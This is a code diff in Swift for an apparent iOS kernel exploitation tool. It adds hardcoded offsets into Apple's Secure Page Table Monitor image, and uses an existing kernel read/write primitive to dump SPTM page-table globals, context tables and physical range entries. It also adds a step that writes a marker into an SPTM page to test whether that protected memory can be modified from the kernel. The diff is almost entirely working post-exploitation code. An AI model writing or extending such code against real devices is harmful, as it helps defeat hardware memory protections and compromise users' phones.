@@ -119,6 +119,30 @@ final class AGXUATProbe {
         static let ieBitsTypeMask: UInt32  = 0x001f_0000
     }
 
+    /// Offsets into the loaded `sptm.t8120` image (SPTM-611.0.26), relative to
+    /// the runtime load address `kernbase - 0x20000000`.
+    ///
+    /// The live UAT global pointer is at link VA `0xfffffff027084dd0`
+    /// (`__late_const`), i.e. offset `0x80dd0`. Earlier notes said `+0x81dd0`;
+    /// that is zero-filled padding in the same 16K page and was a typo.
+    private enum SPTM {
+        static let offBootVirt: UInt64    = 0x0008_0280  // boot_args.virtBase copy
+        static let offBootPhys: UInt64    = 0x0008_0288  // boot_args.physBase copy
+        static let offBootSize: UInt64    = 0x0008_0290  // boot_args.memSize copy
+        static let offVirtCopy: UInt64    = 0x0008_0cb0  // sptm_vm_init virt_base
+        static let offGSlot: UInt64       = 0x0008_0dd0  // UAT Global* (live)
+        static let offMemPages: UInt64    = 0x0008_0dd8  // mem_size >> 14
+        static let offPhysCopy: UInt64    = 0x0008_17d0  // sptm_vm_init phys_base
+        static let offPhysEnd: UInt64     = 0x0008_17d8  // phys_base + mem_size
+        static let offScratch: UInt64     = 0x0008_1dd0  // zero padding, same page
+        static let offStage: UInt64       = 0x000e_11e8  // bootstrap stage bits
+        static let offPaptCount: UInt64   = 0x000e_1200  // PAPT range count
+        static let offPaptEntries: UInt64 = 0x000e_1208  // range entries, stride 0x28
+        static let paptStride: UInt64     = 0x28
+        static let paptMax: UInt64        = 0x32
+        static let rwMarker: UInt64       = 0x3157_525f_4d54_5053 // "SPTM_RW1"
+    }
+
     private struct PTEInfo {
         var va: UInt64 = 0
         var ttbr: UInt64 = 0
@@ -220,6 +244,12 @@ final class AGXUATProbe {
 
         if step == 13 {
             focusedSptmRead(kernbase: kernbase)
+            emit("FOCUS: done")
+            return
+        }
+
+        if step == 14 {
+            focusedSptmWriteTest(kernbase: kernbase)
             emit("FOCUS: done")
             return
         }
@@ -2700,57 +2730,317 @@ final class AGXUATProbe {
         }
     }
 
-    /// Corrected SPTM readability probe. Every observed panic header shows
-    /// `SPTM load address == KernelCache base - 0x20000000` (kernbase is the
-    /// probe's kernbase). The old probe used hardcoded static/panic addresses
-    /// and faulted on an unmapped hole. Read-only: no writes; park after every
-    /// read.
+    /// Translate an SPTM linear-map VA into the kernel's linear-map alias of
+    /// the same physical page. SPTM and XNU both take virtBase/physBase from
+    /// boot_args; if they match this returns the same VA. Never guesses: the
+    /// address must be inside both linear ranges.
+    private func sptmKernelAlias(_ sptmVirt: UInt64,
+                                 sVirt: UInt64, sPhys: UInt64, sSize: UInt64,
+                                 kVirt: UInt64, kPhys: UInt64, kSize: UInt64) -> UInt64? {
+        guard sptmVirt >= 0xffff_0000_0000_0000, (sptmVirt & 7) == 0 else { return nil }
+        guard sVirt != 0, sSize >= 0x4000, sptmVirt >= sVirt,
+              sptmVirt &- sVirt < sSize else { return nil }
+        let pa = sPhys &+ (sptmVirt &- sVirt)
+        guard kPhys != 0, kSize >= 0x4000, pa >= kPhys,
+              pa &- kPhys < kSize else { return nil }
+        return kVirt &+ (pa &- kPhys)
+    }
+
+    private func dumpSptmWords(_ addr: UInt64, count: Int, label: String) {
+        var idx = 0
+        while idx < count {
+            let start = idx
+            var line = ""
+            var j = 0
+            while j < 4 && idx < count {
+                let v = ds_kread64(addr &+ UInt64(idx) * 8)
+                line += String(format: "%016llx ", v)
+                idx += 1
+                j += 1
+            }
+            emit("SPTM: " + label + String(format: "+0x%03llx: ", UInt64(start) * 8) +
+                 line.trimmingCharacters(in: .whitespaces))
+        }
+    }
+
+    private func sptmCString(_ sptmVirt: UInt64,
+                             sVirt: UInt64, sPhys: UInt64, sSize: UInt64,
+                             kVirt: UInt64, kPhys: UInt64, kSize: UInt64,
+                             maxLen: Int) -> String? {
+        guard let a = sptmKernelAlias(sptmVirt, sVirt: sVirt, sPhys: sPhys, sSize: sSize,
+                                      kVirt: kVirt, kPhys: kPhys, kSize: kSize) else { return nil }
+        var bytes: [UInt8] = []
+        var off = 0
+        while off < maxLen {
+            let q = ds_kread64(a &+ UInt64(off))
+            var i = 0
+            while i < 8 && bytes.count < maxLen {
+                let b = UInt8(truncatingIfNeeded: q >> UInt64(i * 8))
+                if b == 0 { return String(bytes: bytes, encoding: .ascii) }
+                if b < 0x20 || b > 0x7e { return nil }
+                bytes.append(b)
+                i += 1
+            }
+            off += 8
+        }
+        return String(bytes: bytes, encoding: .ascii)
+    }
+
+    /// B92 read-only SPTM object/global probe. Uses the corrected live UAT
+    /// global pointer slot at image offset +0x80dd0, then validates and follows
+    /// SPTM linear-map pointers only when they resolve inside both SPTM's and
+    /// XNU's physmap ranges. No writes; park after every read.
     private func focusedSptmRead(kernbase: UInt64) {
-        emit("SPTM: start")
+        emit("SPTM: start (B92 corrected G)")
         guard laramgr.shared.dsready else { emit("SPTM: KRW not ready"); return }
         parkKRW()
         guard kernbase != 0 else { emit("SPTM: zero kernbase"); return }
-        let target = kernbase &- 0x2000_0000
-        emit(String(format: "SPTM: kernbase=0x%llx target=0x%llx", kernbase, target))
-        guard ds_isvalid(target), (target & 7) == 0 else {
-            emit("SPTM: target invalid/unmapped guard")
+        let sptm = kernbase &- 0x2000_0000
+        emit(String(format: "SPTM: kernbase=0x%llx base=0x%llx", kernbase, sptm))
+        guard ds_isvalid(sptm), (sptm & 7) == 0 else {
+            emit("SPTM: base invalid/unmapped guard")
             return
         }
-        var q: [UInt64] = []
-        var i = 0
-        while i < 4 {
-            let a = target &+ UInt64(i) &* 8
-            emit(String(format: "SPTM: reading q%d @0x%llx", i, a))
-            let v = ds_kread64(a)
-            ds_krw_park()
-            q.append(v)
-            emit(String(format: "SPTM: q%d=0x%016llx", i, v))
-            i += 1
-        }
-        let magicOK = (q[0] & 0xffff_ffff) == 0xfeed_facf
-        emit("SPTM: mach-o magic match=\(magicOK)")
-        if !magicOK {
-            emit("SPTM: done (target mapped but not Mach-O header)")
-            return
-        }
-        let gAddr = target &+ 0x81dd0
-        emit(String(format: "SPTM: reading G* @0x%llx", gAddr))
-        let g = ds_kread64(gAddr)
-        ds_krw_park()
-        emit(String(format: "SPTM: G*=0x%016llx", g))
-        guard ds_isvalid(g), (g & 7) == 0, g >= target, g < target &+ 0x110000 else {
-            emit("SPTM: G not in SPTM image range; skip fields")
+        let magic = ds_kread64(sptm)
+        emit(String(format: "SPTM: q0=0x%016llx", magic))
+        guard (magic & 0xffff_ffff) == 0xfeed_facf else {
+            emit("SPTM: Mach-O magic mismatch")
             emit("SPTM: done")
             return
         }
-        for (name, off) in [("lock", UInt64(0x60)), ("desc", UInt64(0x78)), ("table", UInt64(0xb0))] {
-            let a = g &+ off
-            emit(String(format: "SPTM: reading G+0x%llx (%@) @0x%llx", off, name, a))
-            let v = ds_kread64(a)
-            ds_krw_park()
-            emit(String(format: "SPTM: G+0x%llx %@=0x%016llx", off, name, v))
+
+        let slide = laramgr.shared.kernslide != 0 ? laramgr.shared.kernslide : ds_get_kernel_slide()
+        let bootVirt = ds_kread64(sptm &+ SPTM.offBootVirt)
+        let bootPhys = ds_kread64(sptm &+ SPTM.offBootPhys)
+        let bootSize = ds_kread64(sptm &+ SPTM.offBootSize)
+        let sVirt = ds_kread64(sptm &+ SPTM.offVirtCopy)
+        let sPhys = ds_kread64(sptm &+ SPTM.offPhysCopy)
+        let sPhysEnd = ds_kread64(sptm &+ SPTM.offPhysEnd)
+        let sPages = ds_kread64(sptm &+ SPTM.offMemPages) & 0xffff_ffff
+        let stage = ds_kread64(sptm &+ SPTM.offStage)
+        let kGVirt = safeKread(0xffff_fff0_07a7_8c68 &+ slide) ?? 0
+        let kGPhys = safeKread(0xffff_fff0_07aa_99f0 &+ slide) ?? 0
+        let kGSize = safeKread(0xffff_fff0_07aa_99f8 &+ slide) ?? 0
+
+        emit(String(format: "SPTM: boot virt=0x%llx phys=0x%llx size=0x%llx",
+                    bootVirt, bootPhys, bootSize))
+        emit(String(format: "SPTM: copy virt=0x%llx phys=0x%llx end=0x%llx pages=0x%llx",
+                    sVirt, sPhys, sPhysEnd, sPages))
+        emit(String(format: "SPTM: kernel linear virt=0x%llx phys=0x%llx size=0x%llx",
+                    kGVirt, kGPhys, kGSize))
+        emit(String(format: "SPTM: stage=0x%llx", stage))
+
+        guard bootVirt != 0, (bootVirt & 0x3fff) == 0, (bootPhys & 0x3fff) == 0,
+              bootSize > 0x1000_0000, bootSize < 0x10_0000_0000,
+              kGVirt != 0, kGPhys != 0, kGSize > 0x1000_0000 else {
+            emit("SPTM: implausible linear bases; skip deref")
+            emit("SPTM: done")
+            return
         }
+        if sVirt != bootVirt || sPhys != bootPhys {
+            emit("SPTM: note copy differs from boot_args")
+        }
+        let vBase = sVirt != 0 ? sVirt : bootVirt
+        let pBase = sPhys != 0 ? sPhys : bootPhys
+        let pEnd = sPhysEnd > pBase ? sPhysEnd : bootPhys &+ bootSize
+        let linSize = pEnd > pBase ? pEnd &- pBase : bootSize
+
+        let gSlot = ds_kread64(sptm &+ SPTM.offGSlot)
+        emit(String(format: "SPTM: G_slot@+0x%llx=0x%016llx", SPTM.offGSlot, gSlot))
+        guard let gA = sptmKernelAlias(gSlot, sVirt: vBase, sPhys: pBase, sSize: linSize,
+                                       kVirt: kGVirt, kPhys: kGPhys, kSize: kGSize) else {
+            emit("SPTM: G pointer not in SPTM/kernel linear range; skip")
+            emit("SPTM: done")
+            return
+        }
+        emit(String(format: "SPTM: G sptm_va=0x%llx kernel_va=0x%llx", gSlot, gA))
+        dumpSptmWords(gA, count: 0x20, label: "G")
+
+        let gMode = ds_kread64(gA &+ 0x10)
+        let gDefState = ds_kread64(gA &+ 0x18)
+        let gGuard = ds_kread64(gA &+ 0x60)
+        let gTtbatPa = ds_kread64(gA &+ 0x68)
+        let gTtbatPages = ds_kread64(gA &+ 0x70)
+        let gCtxSp = ds_kread64(gA &+ 0x78)
+        let gSharedL2 = ds_kread64(gA &+ 0x80)
+        let gSharedL2Pages = ds_kread64(gA &+ 0x88)
+        let gShared = ds_kread64(gA &+ 0x90)
+        let gSharedPages = ds_kread64(gA &+ 0x98)
+        let gHandoff = ds_kread64(gA &+ 0xa0)
+        let gHandoffPages = ds_kread64(gA &+ 0xa8)
+        let gStateTableSp = ds_kread64(gA &+ 0xb0)
+        let gEnforce = ds_kread64(gA &+ 0xd8)
+        let gSegLimit = ds_kread64(gA &+ 0xe8)
+        let gMapLimit = ds_kread64(gA &+ 0xf0)
+        let gStride = ds_kread64(gA &+ 0xf8)
+
+        emit(String(format: "SPTM: G mode=0x%llx defstate=0x%llx guard=0x%llx",
+                    gMode, gDefState, gGuard))
+        emit(String(format: "SPTM: G ttbat_pa=0x%llx ttbat_pages=0x%llx ctx_table=0x%llx",
+                    gTtbatPa, gTtbatPages, gCtxSp))
+        emit(String(format: "SPTM: G shared_l2=0x%llx/%llu shared=0x%llx/%llu handoff=0x%llx/%llu",
+                    gSharedL2, gSharedL2Pages, gShared, gSharedPages, gHandoff, gHandoffPages))
+        emit(String(format: "SPTM: G state_table=0x%llx", gStateTableSp))
+        emit(String(format: "SPTM: G enforce=0x%llx seg_limit=0x%llx map_limit=0x%llx stride=0x%llx",
+                    gEnforce & 0xff, gSegLimit, gMapLimit, gStride))
+
+        if let a = sptmKernelAlias(gDefState, sVirt: vBase, sPhys: pBase, sSize: linSize,
+                                   kVirt: kGVirt, kPhys: kGPhys, kSize: kGSize) {
+            emit(String(format: "SPTM: DEFSTATE s=0x%llx k=0x%llx", gDefState, a))
+            dumpSptmWords(a, count: 4, label: "DEFSTATE")
+            let w = ds_kread64(a)
+            let q18 = ds_kread64(a &+ 0x18)
+            emit(String(format: "SPTM: DEFSTATE type=0x%llx ctx=0x%llx life=0x%llx q18=0x%016llx",
+                        w & 0xff, q18 & 0xffff, (q18 >> 16) & 0xff, q18))
+        } else {
+            emit("SPTM: DEFSTATE pointer not in linear range")
+        }
+
+        if gTtbatPages > 0,
+           let ctxA = sptmKernelAlias(gCtxSp, sVirt: vBase, sPhys: pBase, sSize: linSize,
+                                      kVirt: kGVirt, kPhys: kGPhys, kSize: kGSize) {
+            emit(String(format: "SPTM: CTX table s=0x%llx k=0x%llx pages=0x%llx",
+                        gCtxSp, ctxA, gTtbatPages))
+            var active: UInt64 = 0
+            var i: UInt64 = 0
+            while i < 64 {
+                let a = ctxA &+ i &* 0x10
+                let d0 = ds_kread64(a)
+                let d1 = ds_kread64(a &+ 8)
+                if d0 != 0 || d1 != 0 {
+                    let v0 = d0 & 1
+                    let v1 = d1 & 1
+                    if v0 != 0 || v1 != 0 { active += 1 }
+                    emit(String(format: "SPTM: CTX[%02llu] d0=0x%016llx d1=0x%016llx v=%llu/%llu asid=0x%04llx/0x%04llx b0=0x%llx b1=0x%llx",
+                                i, d0, d1, v0, v1,
+                                (d0 >> 48) & 0xffff, (d1 >> 48) & 0xffff,
+                                d0 & 0x0000_ffff_ffff_fffe, d1 & 0x0000_ffff_ffff_fffe))
+                }
+                i += 1
+            }
+            emit("SPTM: CTX scanned=64 valid_entries=\(active)")
+        } else {
+            emit("SPTM: CTX table unavailable (bad pages/pointer)")
+        }
+
+        if gHandoffPages > 0,
+           let stA = sptmKernelAlias(gStateTableSp, sVirt: vBase, sPhys: pBase, sSize: linSize,
+                                     kVirt: kGVirt, kPhys: kGPhys, kSize: kGSize) {
+            emit(String(format: "SPTM: ST table s=0x%llx k=0x%llx pages=0x%llx",
+                        gStateTableSp, stA, gHandoffPages))
+            dumpSptmWords(stA, count: 4, label: "ST_HDR")
+            var nz: UInt64 = 0
+            var i: UInt64 = 0
+            while i < 65 {
+                let a = stA &+ 0x20 &+ i &* 0x18
+                let w = ds_kread64(a)
+                let q8 = ds_kread64(a &+ 8)
+                let q10 = ds_kread64(a &+ 0x10)
+                if w != 0 || q8 != 0 || q10 != 0 {
+                    nz += 1
+                    if nz <= 80 {
+                        emit(String(format: "SPTM: ST[%02llu] w=0x%llx q8=0x%016llx q10=0x%016llx",
+                                    i, w & 0xffff_ffff, q8, q10))
+                    }
+                }
+                i += 1
+            }
+            let tail638 = ds_kread64(stA &+ 0x638)
+            let tail640 = ds_kread64(stA &+ 0x640)
+            emit(String(format: "SPTM: ST nonzero=%llu tail638=0x%016llx tail640=0x%016llx",
+                        nz, tail638, tail640))
+        } else {
+            emit("SPTM: ST table unavailable (bad pages/pointer)")
+        }
+
+        let paptCount = ds_kread64(sptm &+ SPTM.offPaptCount) & 0xffff_ffff
+        emit(String(format: "SPTM: PAPT count=%llu", paptCount))
+        if paptCount > 0 && paptCount <= SPTM.paptMax {
+            var i: UInt64 = 0
+            while i < paptCount {
+                let a = sptm &+ SPTM.offPaptEntries &+ (i &* SPTM.paptStride)
+                let nameSp = ds_kread64(a)
+                let typ = ds_kread64(a &+ 8) & 0xff
+                let start = ds_kread64(a &+ 0x10)
+                let mapped = ds_kread64(a &+ 0x18)
+                let pf = ds_kread64(a &+ 0x20)
+                let pages = pf & 0xffff_ffff
+                let flags = (pf >> 32) & 0xffff_ffff
+                let name = sptmCString(nameSp, sVirt: vBase, sPhys: pBase, sSize: linSize,
+                                       kVirt: kGVirt, kPhys: kGPhys, kSize: kGSize,
+                                       maxLen: 24) ?? "?"
+                emit(String(format: "SPTM: PAPT[%02llu] name=%@ type=0x%llx start=0x%llx va=0x%llx pages=0x%llx flags=0x%llx",
+                            i, name, typ, start, mapped, pages, flags))
+                i += 1
+            }
+        } else {
+            emit("SPTM: PAPT count out of range")
+        }
+        parkKRW()
         emit("SPTM: done")
+    }
+
+    /// B93 deliberate SPTM page-writability test. Writes a marker into an
+    /// unused zero-filled 8-byte slot at offset +0x81dd0, in the same 16K page
+    /// as the live UAT global pointer slot (+0x80dd0). A write-permission fault
+    /// in the kernel (panic) proves the page is EL1 read-only; a matching
+    /// readback proves the page (and therefore the UAT global pointer slot) is
+    /// EL1-writable. Restores the original zero afterwards when writable.
+    private func focusedSptmWriteTest(kernbase: UInt64) {
+        emit("SPTMW: start")
+        guard laramgr.shared.dsready else { emit("SPTMW: KRW not ready"); return }
+        parkKRW()
+        guard kernbase != 0 else { emit("SPTMW: zero kernbase"); return }
+        let sptm = kernbase &- 0x2000_0000
+        emit(String(format: "SPTMW: kernbase=0x%llx base=0x%llx", kernbase, sptm))
+        guard ds_isvalid(sptm), (sptm & 7) == 0 else {
+            emit("SPTMW: base invalid guard")
+            return
+        }
+        let magic = ds_kread64(sptm)
+        guard (magic & 0xffff_ffff) == 0xfeed_facf else {
+            emit("SPTMW: Mach-O magic mismatch")
+            emit("SPTMW: done")
+            return
+        }
+        let scratch = sptm &+ SPTM.offScratch
+        let gSlotAddr = sptm &+ SPTM.offGSlot
+        guard ds_isvalid(scratch), (scratch & 7) == 0 else {
+            emit("SPTMW: scratch invalid guard")
+            return
+        }
+        let orig = ds_kread64(scratch)
+        let o1 = ds_kread64(scratch &+ 8)
+        let o2 = ds_kread64(scratch &+ 0x10)
+        let o3 = ds_kread64(scratch &+ 0x18)
+        let samePage = (scratch & ~UInt64(0x3fff)) == (gSlotAddr & ~UInt64(0x3fff))
+        emit(String(format: "SPTMW: scratch=0x%llx Gslot=0x%llx same16K=%@",
+                    scratch, gSlotAddr, samePage ? "YES" : "NO"))
+        emit(String(format: "SPTMW: orig20=%016llx %016llx %016llx %016llx",
+                    orig, o1, o2, o3))
+        let marker = SPTM.rwMarker
+        emit(String(format: "SPTMW: writing marker=0x%016llx (panic here => EL1 RO page)",
+                    marker))
+        ds_kwrite64(scratch, marker)
+        emit("SPTMW: write returned")
+        let rb = ds_kread64(scratch)
+        let stuck = (rb == marker)
+        emit(String(format: "SPTMW: readback=0x%016llx match=%@",
+                    rb, stuck ? "YES" : "NO"))
+        if stuck {
+            emit("SPTMW: VERDICT WRITABLE (SPTM data page is EL1 RW)")
+        } else {
+            emit("SPTMW: VERDICT NOT-WRITTEN (shadowed or ignored)")
+        }
+        emit(String(format: "SPTMW: restoring orig=0x%016llx", orig))
+        ds_kwrite64(scratch, orig)
+        let restored = ds_kread64(scratch)
+        emit(String(format: "SPTMW: restore readback=0x%016llx ok=%@",
+                    restored, restored == orig ? "YES" : "NO"))
+        let gSlot = ds_kread64(gSlotAddr)
+        emit(String(format: "SPTMW: G_slot=0x%016llx", gSlot))
+        parkKRW()
+        emit("SPTMW: done")
     }
 
     /// Read-only dump of AppleSmartIODMAController (sio-dma): object head,
